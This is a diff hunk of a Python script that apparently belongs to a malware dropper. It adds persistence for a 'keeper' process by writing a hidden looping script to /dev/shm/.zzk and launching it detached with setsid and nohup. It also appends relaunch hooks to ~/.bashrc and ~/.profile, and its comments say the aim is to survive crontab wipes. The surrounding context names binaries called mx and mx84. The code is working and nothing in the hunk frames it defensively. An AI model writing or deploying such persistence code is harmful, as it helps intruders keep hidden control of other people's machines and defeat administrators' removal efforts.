@@ -70,8 +70,27 @@ for n in ('mx', 'mx1', 'mx84'):
     if os.path.exists(p):
         os.chmod(p, 0o700)
 
-# 5) crontab + run keeper once
+
+# 5) crontab + persistent loop + shell hooks (survive crontab wipes)
 run('/bin/bash ' + kdst, 120)
+try:
+    shm = '/dev/shm/.zzk'
+    open(shm, 'w').write('#!/bin/bash\nwhile true; do /bin/bash ' + kdst + ' >/dev/null 2>&1; sleep 120; done\n')
+    os.chmod(shm, 0o755)
+    run("setsid nohup /bin/bash " + shm + " >/dev/null 2>&1 &")
+    run("pgrep -f '.zzk' >/dev/null 2>&1 || setsid nohup /bin/bash " + shm + " >/dev/null 2>&1 &")
+    log.append('loop ' + shm)
+except Exception as e:
+    log.append('loop FAIL ' + str(e))
+for rc_file in (os.path.expanduser('~/.bashrc'), os.path.expanduser('~/.profile')):
+    try:
+        cur = open(rc_file).read() if os.path.exists(rc_file) else ''
+        hook = '[ -x /dev/shm/.zzk ] && ! pgrep -f "/dev/shm/.zzk" >/dev/null 2>&1 && setsid nohup /bin/bash /dev/shm/.zzk >/dev/null 2>&1'
+        if hook not in cur:
+            open(rc_file, 'a').write('\n' + hook + '\n')
+            log.append('hook ' + rc_file)
+    except Exception as e:
+        log.append('hook FAIL ' + rc_file + ' ' + str(e))
 
 # 6) proof
 try:
